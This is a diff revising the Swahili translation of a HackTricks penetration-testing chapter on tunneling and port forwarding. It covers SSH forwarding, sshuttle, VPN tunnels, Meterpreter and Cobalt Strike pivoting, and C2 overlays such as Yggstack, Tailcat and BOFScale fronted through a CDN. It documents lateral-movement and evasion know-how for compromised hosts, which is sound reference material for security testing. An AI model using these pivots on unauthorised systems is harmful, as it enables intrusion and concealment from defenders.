@@ -1,19 +1,19 @@
-# Tunneling and Port Forwarding
+# <span class="translation-source-anchor" id="tunneling-and-port-forwarding"></span>Uelekezaji wa Njia na Usambazaji wa Porti
 
 {{#include ../banners/hacktricks-training.md}}
 
-Ili kuchapisha huduma ya HTTP au TCP ya ndani kupitia relay ya umma, tazama [kufichua huduma za ndani kwenye intaneti](expose-local-to-the-internet.md). Sura hii inahusu forwarding na pivoting kati ya host.
+Ili kuchapisha huduma ya ndani ya HTTP au TCP kupitia relay ya umma, angalia [kufichua huduma za ndani kwenye intaneti](expose-local-to-the-internet.md). Sura hii inahusu usambazaji na kuhamia kati ya mashine.
 
-## Dokezo la Nmap
+## <span class="translation-source-anchor" id="nmap-tip"></span>Kidokezo cha Nmap
 
 > [!WARNING]
-> Usaidizi wa proxy wa Nmap una mipaka kwenye miunganisho ya TCP na hauathiri uchanganuzi wa ping, port au utambuzi wa OS. Wakati scanner iko nyuma ya proxy ya SOCKS, **zima ugunduzi wa host** (`-Pn`) na utumie **uchanganuzi wa muunganisho wa TCP** (`-sT`).<sup>[[5]](#references)</sup>
+> Usaidizi wa Nmap kwa seva mbadala una mipaka kwenye miunganisho ya TCP na hauathiri uchanganuzi wa ping, porti au ugunduzi wa mfumo wa uendeshaji. Wakati kichanganuzi kiko nyuma ya seva mbadala ya SOCKS, **zima ugunduzi wa seva pangishi** (`-Pn`) na utumie **uchanganuzi wa muunganisho wa TCP** (`-sT`).<sup>[[5]](#references)</sup>
 
 ## **Bash**
 
-**Host -> Jump -> InternalA -> InternalB**
+**Mashine -> Mashine-rukia -> InternalA -> InternalB**
 
-Amri ya mwisho hutumia chaguo za `-u` na `-i` za Evil-WinRM kutambua akaunti na host ya WinRM; port yake chaguomsingi ya WinRM ni 5985.<sup>[[4]](#references)</sup>
+Amri ya mwisho hutumia chaguo za Evil-WinRM `-u` na `-i` kutambua akaunti na mashine pangishi ya WinRM; porti yake chaguomsingi ya WinRM ni 5985.<sup>[[4]](#references)</sup>
 
 ```bash
 # On the jump server connect the port 3333 to the 5985
@@ -33,21 +33,21 @@ evil-winrm -u username -i Jump
 
 ## **SSH**
 
-OpenSSH inaweza kuelekeza miunganisho ya X11, milango yoyote ya TCP, na soketi za Unix-domain kupitia chaneli yake iliyosimbwa kwa njia fiche.<sup>[[6]](#references)</sup>
+OpenSSH inaweza kusambaza miunganisho ya X11, porti za TCP za aina yoyote na soketi za kikoa cha Unix kupitia chaneli yake iliyosimbwa kwa njia fiche.<sup>[[6]](#references)</sup>
 
 Muunganisho wa picha wa SSH (X)
 
-`-Y` huwasha uelekezaji wa X11 unaoaminika, na `-C` huomba data inayoelekezwa ibanwe.<sup>[[6]](#references)</sup>
+`-Y` huwasha usambazaji wa X11 unaoaminika na `-C` huomba mbano wa data inayosambazwa.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### Remote Port2Port
+### <span class="translation-source-anchor" id="remote-port2port"></span>Usambazaji wa Porti ya Mbali kwenda Porti nyingine
 
-Fungua Port mpya kwenye SSH Server --> Port nyingine
+Fungua porti mpya kwenye seva ya SSH --> Porti nyingine
 
-Remote (`-R`) forwarding husikiliza kwenye seva ya SSH na kuunganisha upande wa ndani; anwani ya bind iliyoainishwa hudhibiti ni miingiliano ipi inayoweza kufikia msikilizaji huyo.<sup>[[6]](#references)</sup>
+Usambazaji wa mbali (`-R`) husikiliza kwenye seva ya SSH na kuunganisha upande wa ndani; anwani mahususi ya kufungamanisha hudhibiti violesura vinavyoweza kufikia kisikilizaji hicho.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in port 10521 from everywhere
@@ -57,11 +57,11 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Port2Port
+### Porti kwenda porti nyingine
 
-Local port --> Compromised host (SSH) --> Third_box:Port
+Porti ya ndani --> Mashine iliyodukuliwa (SSH) --> Third_box:Port
 
-Local (`-L`) forwarding husikiliza kwenye client na kuunganisha kwenye destination kutoka upande wa SSH server.<sup>[[6]](#references)</sup>
+Usambazaji wa ndani (`-L`) husikiliza kwenye mteja na kuunganisha kwenye lengwa kutoka upande wa seva ya SSH.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -i ssh_key <user>@<ip_compromised> -L <attacker_port>:<ip_victim>:<remote_port> [-p <ssh_port>] [-N -f]  #This way the terminal is still in your host
@@ -69,19 +69,19 @@ ssh -i ssh_key <user>@<ip_compromised> -L <attacker_port>:<ip_victim>:<remote_po
 sudo ssh -L 631:<ip_victim>:631 -N -f -l <username> <ip_compromised>
 ```
 
-### Port2hostnet (proxychains)
+### <span class="translation-source-anchor" id="port2hostnet-proxychains"></span>Porti kwenda mtandao wa mashine pangishi (proxychains)
 
-Porti ya ndani --> compromised host (SSH) --> Popote
+Porti ya ndani --> Mashine iliyodukuliwa (SSH) --> Popote
 
-Dynamic forwarding (`-D`) huunda listener ya ndani ya SOCKS4/SOCKS5 ambayo miunganisho yake huanzishwa kutoka upande wa mbali.<sup>[[6]](#references)</sup>
+Usambazaji unaobadilika (`-D`) huunda kisikilizaji cha ndani cha SOCKS4/SOCKS5 ambacho miunganisho yake hufunguliwa kutoka upande wa mbali.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -f -N -D <attacker_port> <username>@<ip_compromised> #All sent to local port will exit through the compromised server (use as proxy)
 ```
 
-### Multi-hop kupitia ProxyJump
+### <span class="translation-source-anchor" id="multi-hop-with-proxyjump"></span>Kuruka kati ya mashine nyingi kwa ProxyJump
 
-`-J`/`ProxyJump` huunganisha kwenye target kupitia jump host moja au zaidi zilizotenganishwa kwa koma. Chaguo za forwarding bado zinahusu muunganisho wa mwisho wa SSH, kwa hivyo SOCKS listener iliyo hapa chini hufungua destinations kutoka `internal-target`, si kutoka kwenye bastion ya kwanza. Hii huepusha kuingia kwenye jump host na kuanzisha SSH client ya pili hapo.<sup>[[6]](#references)</sup>
+`-J`/`ProxyJump` huunganisha kwenye lengwa kupitia mashine pangishi moja au zaidi za kurukia, zikitenganishwa kwa koma. Chaguo za usambazaji bado ni za muunganisho wa mwisho wa SSH, kwa hiyo kisikilizaji cha SOCKS hapa chini hufungua miunganisho kuelekea kwenye lengwa la ndani `internal-target`, si kutoka kwenye ngome ya kwanza. Hii inakuepusha kuingia kwenye mashine ya kurukia na kuwasha kiteja kingine cha SSH huko.<sup>[[6]](#references)</sup>
 
 ```bash
 # Reach the final SSH server through two bastions
@@ -91,13 +91,13 @@ ssh -J user1@jump1:22,user2@jump2:22 user3@internal-target
 ssh -J user1@jump1,user2@jump2 -N -D 127.0.0.1:1080 user3@internal-target
 ```
 
-Chaguo mahususi kwa host za kurukia zinapaswa kuwekwa kwenye `~/.ssh/config`; usanidi wa mstari wa amri uliokusudiwa kwa host lengwa hautumiki kiotomatiki kwa host za kati.<sup>[[6]](#references)</sup>
+Chaguo mahususi kwa seva pangishi za kurukia yanapaswa kuwekwa kwenye `~/.ssh/config`; usanidi wa mstari wa amri uliokusudiwa kwa seva lengwa hautumiki moja kwa moja kwa seva pangishi za kati.<sup>[[6]](#references)</sup>
 
-### Reverse Port Forwarding
+### <span class="translation-source-anchor" id="reverse-port-forwarding"></span>Uelekezaji Upya wa Mlango wa Mawasiliano
 
-Hii ni muhimu ili kupata reverse shells kutoka kwa host za ndani kupitia DMZ hadi kwenye host yako:
+Hii ni muhimu kupata makombora ya nyuma kutoka kwa seva pangishi za ndani kupitia DMZ hadi kwenye seva pangishi yako:
 
-Mpangilio wa `GatewayPorts` wa server hudhibiti iwapo remote forward inaweza kufungamana nje ya loopback; thamani yake chaguomsingi ni `no`.<sup>[[7]](#references)</sup>
+Mipangilio ya seva ya `GatewayPorts` hudhibiti kama uelekezaji wa mbali unaweza kufungamanishwa zaidi ya kiolesura cha loopback; chaguo-msingi lake ni `no`.<sup>[[7]](#references)</sup>
 
 ```bash
 ssh -i dmz_key -R <dmz_internal_ip>:443:0.0.0.0:7000 root@10.129.203.111 -vN
@@ -108,9 +108,9 @@ ssh -i dmz_key -R <dmz_internal_ip>:443:0.0.0.0:7000 root@10.129.203.111 -vN
 # to be able to make ssh listen in non internal interfaces in the victim (443 in this case)
 ```
 
-### VPN-Tunnel
+### <span class="translation-source-anchor" id="vpn-tunnel"></span>Handaki la VPN
 
-Mfano huu unaotumia root huunda vifaa vya tunnel kwenye host zote mbili. Server lazima iruhusu tun forwarding, na akaunti iliyochaguliwa lazima iwe na ufikiaji wa kifaa cha tun; `PermitRootLogin yes` ni njia mojawapo ya kutumia akaunti ya `root` hapa.<sup>[[6]](#references)[[7]](#references)</sup>\
+Mfano huu unaotegemea root huunda vifaa vya handaki kwenye seva pangishi zote mbili. Seva lazima iruhusu uelekezaji wa tun na akaunti iliyochaguliwa lazima iweze kufikia kifaa cha tun; `PermitRootLogin yes` ni njia mojawapo ya kutumia akaunti ya `root` hapa.<sup>[[6]](#references)[[7]](#references)</sup>\
 `PermitRootLogin yes`\
 `PermitTunnel yes`
 
@@ -122,36 +122,36 @@ ip addr add 1.1.1.1/32 peer 1.1.1.2 dev tun0 #Server side VPN IP
 ip link set tun0 up #Activate the server side network interface
 ```
 
-Wezesha forwarding upande wa seva
+Washa uelekezaji kwenye upande wa Seva
 
 ```bash
 echo 1 > /proc/sys/net/ipv4/ip_forward
 iptables -t nat -A POSTROUTING -s 1.1.1.2 -o eth0 -j MASQUERADE
 ```
 
-Weka njia mpya upande wa mteja
+Weka njia mpya kwenye upande wa kiteja
 
 ```
 route add -net 10.0.0.0/16 gw 1.1.1.1
 ```
 
 > [!NOTE]
-> **Usalama – Terrapin Attack (CVE-2023-48795)**  
-> OpenSSH 9.6 iliongeza extension ya strict-KEX ili kukabiliana na shambulio la Terrapin la kuvunja integrity ya early-transport. Sasisha pande zote mbili inapowezekana na ufuate maelekezo ya vendor kwa implementations za zamani, badala ya kudhani kuwa channel iliyoforwardiwa inalindwa kwa sababu ya version pekee.<sup>[[8]](#references)</sup>
+> **Usalama – Shambulio la Terrapin (CVE-2023-48795)**  
+> OpenSSH 9.6 iliongeza kiendelezi cha strict-KEX ili kukabiliana na shambulio la Terrapin linalolenga uadilifu wa usafirishaji wa data katika hatua za mwanzo. Sasisha ncha zote mbili inapowezekana na ufuate mwongozo wa wauzaji kwa utekelezaji wa zamani badala ya kudhani kuwa chaneli iliyopitishwa inalindwa na toleo pekee.<sup>[[8]](#references)</sup>
 
 ## SSHUTTLE
 
-Unaweza **tunnel** kupitia **ssh** ili kuelekeza **traffic** yote ya **subnetwork** kupitia host.\
-Kwa mfano, kuelekeza traffic yote inayoenda kwa 10.10.10.0/24
+Unaweza **kupitisha handaki** kupitia **ssh** kwa **trafiki** yote inayoelekea kwenye **mtandao mdogo** kupitia seva pangishi.\
+Kwa mfano, kuelekeza trafiki yote inayoenda 10.10.10.0/24
 
-`sshuttle` hutoa proxying ya uwazi kupitia SSH na inaruhusu kuchagua subnets na kutumia amri maalum ya SSH, kama inavyoonyeshwa hapa chini.<sup>[[9]](#references)</sup>
+`sshuttle` hutoa uwakala wa uwazi kupitia SSH na inasaidia kuchagua mitandao midogo na amri maalum ya SSH kama inavyoonyeshwa hapa chini.<sup>[[9]](#references)</sup>
 
 ```bash
 pip install sshuttle
 sshuttle -r user@host 10.10.10.10/24
 ```
 
-Unganisha kwa kutumia private key
+Unganisha kwa kutumia ufunguo wa faragha
 
 ```bash
 sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
@@ -160,11 +160,11 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 ## Meterpreter
 
-`portfwd` ya Metasploit inasaidia local na remote forwarding, huku moduli yake ya SOCKS proxy ikikusudiwa kufanya kazi na session routes au `autoroute` na kusikiliza kwenye port 1080 kwa chaguomsingi katika mifano hii.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
+`portfwd` ya Metasploit inasaidia uelekezaji wa ndani na wa mbali, huku moduli yake ya seva mbadala ya SOCKS ikikusudiwa kufanya kazi pamoja na njia za kipindi au `autoroute`, na husikiliza kwenye mlango 1080 kwa chaguo-msingi katika mifano hii.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### Port2Port
+### Mlango hadi Mlango
 
-Local port --> Compromised host (active session) --> Third_box:Port
+Mlango wa ndani --> Seva pangishi iliyoathiriwa (kipindi kinachotumika) --> Third_box:Port
 
 ```bash
 # Inside a meterpreter session
@@ -198,11 +198,11 @@ echo "socks4 127.0.0.1 1080" > /etc/proxychains.conf #Proxychains
 
 ## Cobalt Strike
 
-Beacon ya Cobalt Strike inaweza kuelekeza miunganisho ya SOCKS4a/SOCKS5 kupitia Beacon; `rportfwd` hufunga porti kwenye hosti iliyoathiriwa, huku `rportfwd_local` ikianzisha muunganisho wa kwenda kwenye lengwa kutoka kwa mteja wa Cobalt Strike.<sup>[[13]](#references)[[14]](#references)</sup>
+Beacon ya Cobalt Strike inaweza kupitisha miunganisho ya SOCKS4a/SOCKS5 kupitia Beacon; `rportfwd` hufungamanisha kwenye seva pangishi iliyoathiriwa, huku `rportfwd_local` ikianzisha muunganisho wa lengwa kutoka kwa kiteja cha Cobalt Strike.<sup>[[13]](#references)[[14]](#references)</sup>
 
-### SOCKS proxy
+### <span class="translation-source-anchor" id="socks-proxy"></span>Proksi ya SOCKS
 
-Fungua porti kwenye Team Server kwenye interfaces zinazopaswa kuelekeza trafiki kupitia Beacon.<sup>[[13]](#references)</sup>
+Fungua mlango kwenye Seva ya Timu kwenye violesura vinavyopaswa kuelekeza trafiki kupitia Beacon.<sup>[[13]](#references)</sup>
 
 ```bash
 beacon> socks 1080
@@ -215,34 +215,34 @@ proxychains nmap -n -Pn -sT -p445,3389,5985 10.10.17.25
 ### rPort2Port
 
 > [!WARNING]
-> Katika hali hii, **port hufunguliwa kwenye host ya Beacon**, si kwenye Team Server, na traffic hutumwa kwa Team Server kisha kutoka hapo hadi host:port iliyoonyeshwa.<sup>[[14]](#references)</sup>
+> Katika hali hii, **mlango hufunguliwa kwenye seva pangishi ya Beacon**, si kwenye Seva ya Timu, na trafiki hutumwa kwa Seva ya Timu kisha kutoka hapo kwenda kwa seva pangishi:mlango uliobainishwa.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd [bind port] [forward host] [forward port]
 rportfwd stop [bind port]
 ```
 
-Mwongozo wa reverse-forwarding unaeleza tabia ifuatayo:<sup>[[14]](#references)</sup>
+Mwongozo wa uelekezaji wa mlango wa kurudi nyuma unabainisha tabia ifuatayo:<sup>[[14]](#references)</sup>
 
-- Reverse port forward ya Beacon imeundwa **ku-tunnel traffic hadi Team Server, si kwa ku-relay traffic kati ya mashine mahususi**.
-- Traffic **hu-tunnel ndani ya traffic ya C2 ya Beacon**, ikijumuisha viungo vya P2P.
-- Kwa kawaida, ports za juu huepuka vizuizi vya privileged ports, lakini sera ya OS lengwa na listeners zilizopo bado hutumika.
+- Uelekezaji wa mlango wa kurudi nyuma wa Beacon umeundwa **kupeleka trafiki kwa njia fiche hadi kwenye Seva ya Timu, si kuipitisha kati ya mashine mahususi**.
+- Trafiki **hupitishwa kwa njia fiche ndani ya trafiki ya C2 ya Beacon**, ikijumuisha viungo vya P2P.
+- Kwa kawaida, milango ya nambari kubwa huepuka vizuizi vya milango inayohitaji mapendeleo maalum, lakini sera za mfumo wa uendeshaji lengwa na huduma ambazo tayari zinasikiliza bado hutumika.
 
-### rPort2Port local
+### <span class="translation-source-anchor" id="rport2port-local"></span>rPort2Port ya ndani
 
 > [!WARNING]
-> Katika hali hii, **port hufunguliwa kwenye host ya Beacon**, si kwenye Team Server, na **traffic hutumwa kwa client ya Cobalt Strike** (si kwa Team Server), kisha kutoka hapo hadi kwenye host:port iliyoonyeshwa.<sup>[[14]](#references)</sup>
+> Katika hali hii, **mlango hufunguliwa kwenye seva pangishi ya Beacon**, si kwenye Seva ya Timu, na **trafiki hutumwa kwa mteja wa Cobalt Strike** (si kwa Seva ya Timu), kisha kutoka hapo kwenda kwa seva pangishi:mlango uliobainishwa.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd_local [bind port] [forward host] [forward port]
 rportfwd_local stop [bind port]
 ```
 
-## Overlay ya userspace ya Yggdrasil kwa kutumia yggstack
+## <span class="translation-source-anchor" id="yggdrasil-userspace-overlay-with-yggstack"></span>Mchanganyiko wa mtandao wa juu wa Yggdrasil katika nafasi ya mtumiaji kwa kutumia yggstack
 
-[Yggstack](https://github.com/yggdrasil-network/yggstack) hujiunga na mesh ya IPv6 iliyosimbwa ya Yggdrasil bila kiolesura cha TUN au ruhusa za msimamizi. Hutoa listener ya ndani ya SOCKS5 kwa miunganisho inayoingia kwenye overlay na forwarding ya TCP katika mwelekeo wowote.<sup>[[64]](#references)</sup> Pivot lazima iweze kufikia peer iliyosanidiwa, na endpoint ya operator pia lazima ijiunge na mesh ili kufikia anwani yake ya overlay.<sup>[[65]](#references)</sup>
+[Yggstack](https://github.com/yggdrasil-network/yggstack) hujiunga na mtandao mseto wa IPv6 uliosimbwa kwa njia fiche wa Yggdrasil bila kiolesura cha TUN au mapendeleo ya msimamizi. Hutoa kisikilizaji cha ndani cha SOCKS5 kwa miunganisho inayoingia kwenye mtandao wa juu na uelekezaji wa TCP kwenda pande zote mbili.<sup>[[64]](#references)</sup> Njia ya upitishaji lazima iweze kufikia rika lililowekwa, na kifaa cha mwisho cha opereta lazima pia kiungane na mtandao mseto ili kufikia anwani yake ya mtandao wa juu.<sup>[[65]](#references)</sup>
 
-Tengeneza configuration na uongeze URI ya peer inayofikika kwenye sehemu yake ya `Peers`, kisha uchague listener ya SOCKS au hali ya kufichua port ya mbali.<sup>[[64]](#references)[[65]](#references)</sup> Hali hii ya mwisho hufichua huduma iliyofungwa kwenye `127.0.0.1:8080` kupitia port `18080` ya anwani ya Yggdrasil ya node, si kwenye Internet ya kawaida. Kwenye mesh ya umma, node nyingine za overlay zinaweza kufikia huduma iliyofichuliwa, kwa hiyo muunganisho wa peer si mpaka wa udhibiti wa ufikiaji.<sup>[[64]](#references)[[66]](#references)</sup> Amri zilizo hapa chini ni uendeshaji mbadala wa node hiyo hiyo.<sup>[[64]](#references)</sup>
+Tengeneza usanidi na uongeze URI ya rika linaloweza kufikiwa kwenye sehemu yake ya `Peers`, kisha uchague kisikilizaji cha SOCKS au hali ya kufichua mlango wa mbali.<sup>[[64]](#references)[[65]](#references)</sup> Hali ya pili hufichua huduma iliyofungwa kwenye `127.0.0.1:8080` kupitia mlango `18080` wa anwani ya Yggdrasil ya nodi, si kwenye Intaneti ya kawaida. Kwenye mtandao mseto wa umma, nodi nyingine za mtandao wa juu zinaweza kufikia huduma iliyofichuliwa, kwa hiyo muunganisho wa rika si mpaka wa kudhibiti ufikiaji.<sup>[[64]](#references)[[66]](#references)</sup> Amri zilizo hapa chini ni utekelezaji mbadala wa nodi hiyo hiyo.<sup>[[64]](#references)</sup>
 
 ```bash
 ./yggstack -genconf > yggdrasil.conf
@@ -251,15 +251,15 @@ Tengeneza configuration na uongeze URI ya peer inayofikika kwenye sehemu yake ya
 ./yggstack -useconffile yggdrasil.conf -remote-tcp 18080:127.0.0.1:8080
 ```
 
-Agent ya Go inaweza kupachika stack ya userspace badala ya kuzindua mchakato tofauti wa `yggstack`. ESET ilieleza utekelezaji uliounda utambulisho mpya wa Ed25519 kila ulipoanza, na hivyo kubadilisha anwani yake ya overlay ya IPv6, na kuweka `NodeInfo` tupu pamoja na `NodeInfoPrivacy` ili kupunguza metadata ya nodi inayofichuliwa. Iliwasiliana na endpoint ya HTTPS ndani ya mesh na ingeweza kufichua listener ya TCP ya ndani kupitia anwani yake ya overlay.<sup>[[64]](#references)[[67]](#references)</sup>
+Wakala wa Go unaweza kupachika mfumo wa nafasi ya mtumiaji badala ya kuanzisha mchakato tofauti wa `yggstack`. ESET iliandika kuhusu utekelezaji uliotengeneza utambulisho mpya wa Ed25519 kila unapoanza, na hivyo kubadilisha anwani yake ya IPv6 ya mtandao wa juu, na kuweka `NodeInfo` tupu pamoja na `NodeInfoPrivacy` ili kupunguza metadata ya nodi inayofichuliwa. Iliwasiliana na kituo cha HTTPS ndani ya mtandao mseto na ingeweza kufichua kisikilizaji cha ndani cha TCP kupitia anwani yake ya mtandao wa juu.<sup>[[64]](#references)[[67]](#references)</sup>
 
-Overlay inaweza kuficha lengwa la mwisho lisitambulike kwenye mwonekano wa kawaida wa egress, lakini haiwezi kuficha miunganisho ya peer au anwani ya IP ya chanzo inayoonekana kwa peers wa moja kwa moja. Yggdrasil haitoi kutokujulikana.<sup>[[66]](#references)[[67]](#references)</sup> Angalia [faragha ya mtandao na muunganisho usiotambulisha mtumiaji](../privacy/network-privacy-and-anonymous-connectivity.md) kwa tofauti kati ya usafirishaji uliosimbwa kwa njia fiche na kutokujulikana.
+Mtandao wa juu unaweza kuficha lengwa la mwisho lisitambulike katika mwonekano wa kawaida wa trafiki inayotoka, lakini hauwezi kuficha miunganisho ya rika au anwani ya IP ya chanzo inayoonekana kwa rika za moja kwa moja. Yggdrasil haitoi kutokujulikana.<sup>[[66]](#references)[[67]](#references)</sup> Tazama [faragha ya mtandao na muunganisho usiojulikana](../privacy/network-privacy-and-anonymous-connectivity.md) ili kuelewa tofauti kati ya usafirishaji uliosimbwa kwa njia fiche na kutokujulikana.
 
-## Tailcat: uelekezaji wa TCP wa userspace bila akaunti
+## <span class="translation-source-anchor" id="tailcat-accountless-userspace-tcp-forwarding"></span>Tailcat: uelekezaji wa TCP katika nafasi ya mtumiaji bila akaunti
 
-Tailcat hutumia data plane ya WireGuard/NAT-traversal/DERP ya Tailscale bila control plane ya Tailscale. Haihitaji akaunti ya Tailscale wala ruhusa za msimamizi, na haisakinishi host routes wala kubadilisha DNS. Tofauti na [Tailscale Serve/Funnel](expose-local-to-the-internet.md#tailscale-funnel--serve) au [tailnet ya BOFScale inayoendeshwa ndani ya mchakato](#bofscale---cdn-fronted-in-process-tailnet), seva hushiriki *anwani ya tailcat* nje ya njia ya kawaida. Mteja hutumia anwani hiyo kufikia port inayotolewa na nodi ya mbali.<sup>[[62]](#references)</sup>
+Tailcat hutumia njia ya data ya WireGuard/uvukaji wa NAT/DERP ya Tailscale bila kutumia njia yake ya udhibiti. Haihitaji akaunti ya Tailscale wala ruhusa za msimamizi, na haisakinishi njia za mtandao za seva pangishi wala kubadilisha DNS. Tofauti na [Tailscale Serve/Funnel](expose-local-to-the-internet.md#tailscale-funnel--serve) au [tailnet ya BOFScale ndani ya mchakato](#bofscale---cdn-fronted-in-process-tailnet), seva hushiriki *anwani ya tailcat* kupitia njia tofauti. Mteja hutumia anwani hiyo kufikia mlango unaotolewa na nodi ya mbali.<sup>[[62]](#references)</sup>
 
-Kwa huduma ya TCP ambayo tayari inasikiliza kwenye port `4444` ya nodi ya mbali, anzisha `serve` hapo kisha upitishe anwani itakayoonyeshwa kwa `forward` kwenye mteja. Amri ya pili hufunga `127.0.0.1:18080` kwa chaguomsingi, kwa hivyo mchakato wa ndani unaotumia soketi za kawaida za TCP pekee unaweza kuunganisha kwenye port hiyo ya loopback huku Tailcat ikisafirisha trafiki yake hadi port `4444` ya mbali.<sup>[[62]](#references)</sup> Nambari za port si maalum kwa Tailcat.<sup>[[62]](#references)</sup>
+Kwa huduma ya TCP ambayo tayari inasikiliza kwenye mlango `4444` kwenye nodi ya mbali, anzisha `serve` hapo na upitishe anwani iliyochapishwa kwa `forward` kwenye mteja. Amri ya pili hufunga `127.0.0.1:18080` kwa chaguomsingi, kwa hivyo mchakato wa ndani unaotumia soketi za kawaida za TCP pekee unaweza kuunganishwa kwenye mlango huo wa loopback huku Tailcat ikibeba trafiki yake hadi kwenye mlango wa mbali `4444`.<sup>[[62]](#references)</sup> Nambari za milango si maalum kwa Tailcat.<sup>[[62]](#references)</sup>
 
 ```bash
 # Remote node with a service on localhost:4444
@@ -268,34 +268,34 @@ tailcat serve 4444
 tailcat forward <tc-address> 18080:4444
 ```
 
-Anwani ina public key ya WireGuard ya server na, kwa chaguomsingi katika matoleo ya sasa, pre-shared key. Ichukulie kama credential: server isiyo na vizuizi humkubali peer anayejua anwani hiyo. Anwani ya muda huacha kufanya kazi server inapoisha. Key ya `default` iliyohifadhiwa hufanya `serve` ya kawaida itumie tena anwani thabiti katika uendeshaji unaofuata, kwa hiyo angalia ujumbe wa kuanzisha na uweke vizuizi kwa clients kwa kutumia `serve --allow` ikiwa anwani inaweza kufichuka.<sup>[[62]](#references)</sup>
+Anwani hiyo ina ufunguo wa umma wa WireGuard wa seva na, kwa chaguomsingi katika matoleo ya sasa, ufunguo wa awali unaoshirikiwa. Ichukulie kama kitambulisho cha siri: seva isiyo na vizuizi humkubali rika anayejua anwani hiyo. Anwani ya muda huacha kufanya kazi seva inapotoka. Ufunguo `default` uliohifadhiwa hufanya `serve` ya kawaida itumie tena anwani thabiti katika uendeshaji unaofuata, kwa hiyo angalia ujumbe wa uanzishaji na uweke vizuizi kwa wateja kwa `serve --allow` iwapo anwani inaweza kufichuka.<sup>[[62]](#references)</sup>
 
-Miunganisho inaweza kutumia njia ya moja kwa moja ya UDP au relay ya DERP. Hii huepusha hitaji la domain maalum ya C2 lakini haifanyi shughuli za mtandao kutoweka.<sup>[[62]](#references)[[63]](#references)</sup>
+Miunganisho inaweza kutumia njia ya moja kwa moja ya UDP au relay ya DERP. Hii huepusha hitaji la kikoa mahususi cha C2, lakini haifanyi shughuli za mtandao kutoweka.<sup>[[62]](#references)[[63]](#references)</sup>
 
-## BOFScale - tailnet ya ndani ya mchakato inayopitishwa kupitia CDN
+## <span class="translation-source-anchor" id="bofscale---cdn-fronted-in-process-tailnet"></span>BOFScale - tailnet ya ndani ya mchakato inayotumia CDN mbele yake
 
-[BOFScale](https://github.com/NetSPI/BOFscale) huendesha overlay ya Tailscale iliyorekebishwa ndani ya Windows C2 implant bila kusakinisha TUN driver au service. Vipengele vyake vitatu ni BOF-PE ya `tailscaled` ya CGo `c-shared` inayofanya kazi asynchronously, BOF-PE ndogo ya C++ inayowasiliana na local API, na daraja la TCP-to-SOCKS5 la `socksportfwd` linalofanya kazi asynchronously.<sup>[[53]](#references)[[54]](#references)</sup>
+[BOFScale](https://github.com/NetSPI/BOFscale) huendesha mtandao funiko wa Tailscale uliorekebishwa ndani ya implant ya Windows C2 bila kusakinisha kiendeshi au huduma ya TUN. Vipengele vyake vitatu ni BOF-PE ya `c-shared` ya CGo ya asinchroni `tailscaled`, BOF-PE ndogo ya C++ inayowasiliana na API ya ndani, na daraja la TCP-hadi-SOCKS5 la asinchroni `socksportfwd`.<sup>[[53]](#references)[[54]](#references)</sup>
 
-### TS2021 na DERP zinazoendana na CDN
+### <span class="translation-source-anchor" id="cdn-compatible-ts2021-and-derp"></span>TS2021 na DERP zinazooana na CDN
 
-Kwa kawaida, Tailscale hutumia HTTP upgrades za umiliki kwa control channel ya TS2021 inayotumia Noise na relay ya DERP. BOFScale huhifadhi byte streams hizo lakini huzibeba ndani ya RFC 6455 WebSockets, kwa kutumia `Sec-WebSocket-Protocol: ts2021` au `derp`, ili origin ya Headscale/DERP inayodhibitiwa na operator iweze kuwekwa nyuma ya CDN inayokubali WebSocket upgrades za kawaida pekee. Client iliyorekebishwa hujaribu tena TS2021 kupitia WebSockets baada ya HTTP `500`, hujaribu tena DERP baada ya HTTP `426`, na hufanya DERP WebSocket dialer itumie usanidi wa host proxy; BOF huweka `TS_DEBUG_DERP_WS_CLIENT=1` ili kuruka jaribio la kwanza linalojulikana kushindwa.<sup>[[53]](#references)[[54]](#references)</sup>
+Kwa kawaida Tailscale hutumia uboreshaji wa HTTP wa kipekee kwa ajili ya chaneli ya udhibiti ya TS2021 inayotumia Noise na relay ya DERP. BOFScale huhifadhi mitiririko hiyo ya baiti lakini huiwasilisha kupitia WebSocket za RFC 6455, kwa kutumia `Sec-WebSocket-Protocol: ts2021` au `derp`, ili chanzo cha Headscale/DERP kinachodhibitiwa na mwendeshaji kiweze kuwekwa nyuma ya CDN inayokubali tu uboreshaji wa kawaida wa WebSocket. Mteja uliorekebishwa hujaribu tena TS2021 kupitia WebSocket baada ya HTTP `500`, hujaribu tena DERP baada ya HTTP `426`, na hufanya kipiga simu cha WebSocket cha DERP kiheshimu usanidi wa proksi wa seva pangishi; BOF huweka `TS_DEBUG_DERP_WS_CLIENT=1` ili kuruka jaribio la kwanza linalojulikana kushindwa.<sup>[[53]](#references)[[54]](#references)</sup>
 
-CDN na origin proxy lazima zihifadhi WebSocket upgrades za `/ts2021` na `/derp`, ziwasilishe `/key` kama HTTP ya kawaida, na zizime read/write timeouts za ndani kwa sababu relay sessions zinaweza kubaki wazi bila kikomo. Usanidi wa Headscale uliotolewa huwasha `verify_clients`, huchapisha DERP map iliyopachikwa ya operator pekee, na huacha `derp.urls` tupu ili kuzuia fallback kwa relays zinazoendeshwa na Tailscale.<sup>[[53]](#references)[[54]](#references)</sup>
